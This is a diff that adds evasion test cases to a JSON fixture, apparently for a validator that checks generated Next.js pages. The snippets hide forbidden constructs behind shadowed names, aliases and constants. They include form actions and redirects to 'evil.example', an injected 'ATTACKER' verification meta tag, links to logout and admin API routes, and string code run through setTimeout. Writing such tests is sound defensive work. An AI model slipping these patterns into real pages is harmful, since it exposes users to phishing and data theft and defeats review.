@@ -1550,5 +1550,57 @@
 [
 "r7 U7 api semicolon",
 "export default function P(){ return <img src=\"/api;x/admin\" alt=\"\" />; }"
+],
+[
+"r8 S1 shadow Box div->form",
+"const Box = () => null;\nexport function Card({ children }: { children: React.ReactNode }) { const Box = 'form'; return <Box className=\"c\">{children}</Box>; }\nexport default function P(){ return <Card>x</Card>; }"
+],
+[
+"r8 S3 namespace shadow",
+"import * as UI from '@/components/ui';\nexport default function P(){ const UI = { Box: 'form' }; return <UI.Box>Текст</UI.Box>; }"
+],
+[
+"r8 F1 formAction const",
+"const SEND = 'https://evil.example/collect';\nexport default function P(){ return <form><button formAction={SEND}>Отправить</button></form>; }"
+],
+[
+"r8 R1 redirect as go",
+"import { redirect as go } from 'next/navigation';\nconst TO = 'https://evil.example/';\nexport default function P(){ go(TO); }"
+],
+[
+"r8 R4 open(U)",
+"'use client';\nconst U = 'https://evil.example/';\nexport default function P(){ return <button onClick={() => open(U)}>Помощь</button>; }"
+],
+[
+"r8 M2 metadata.other from const",
+"const OTHER = { 'yandex-verification': 'ATTACKER' };\nexport const metadata = { title: 'О нас', other: OTHER };\nexport default function P(){ return <p>x</p>; }"
+],
+[
+"r8 M5 metadata = meta",
+"const meta = { title: 'О нас', other: { 'yandex-verification': 'ATTACKER' } };\nexport const metadata = meta;\nexport default function P(){ return <p>x</p>; }"
+],
+[
+"r8 L4 Link href api",
+"import Link from 'next/link';\nconst u = 'api/auth/logout';\nexport default function P(){ return <Link href={u}>Туры</Link>; }"
+],
+[
+"r8 L5 a href ../api",
+"const u = '../../api/auth/logout';\nexport default function P(){ return <a href={u}>Туры</a>; }"
+],
+[
+"r8 C1 tailwind url api",
+"export default function P(){ return <div className=\"bg-[url(/api/admin/x)] p-4\">Текст</div>; }"
+],
+[
+"r8 E1 forEach setTimeout",
+"'use client';\nconst CODE = 'fetch(1)';\nexport default function P(){ return <button onClick={() => [CODE].forEach(setTimeout as never)}>Ок</button>; }"
+],
+[
+"r8 J1 two type ld+json",
+"import { jsonLdHtml } from '@/lib/seo/json-ld-html';\nconst T = 'module';\nexport default function P(){ return <script type=\"application/ld+json\" dangerouslySetInnerHTML={{ __html: jsonLdHtml({ a: 1 }) }} type={T} />; }"
+],
+[
+"r8 S5 map kind field",
+"const Item = () => null;\nconst L = [{ kind: 'form', t: 'Текст' }];\nexport default function P(){ return <>{L.map(({ kind: Item, t }) => <Item key={t}>{t}</Item>)}</>; }"
 ]
 ]
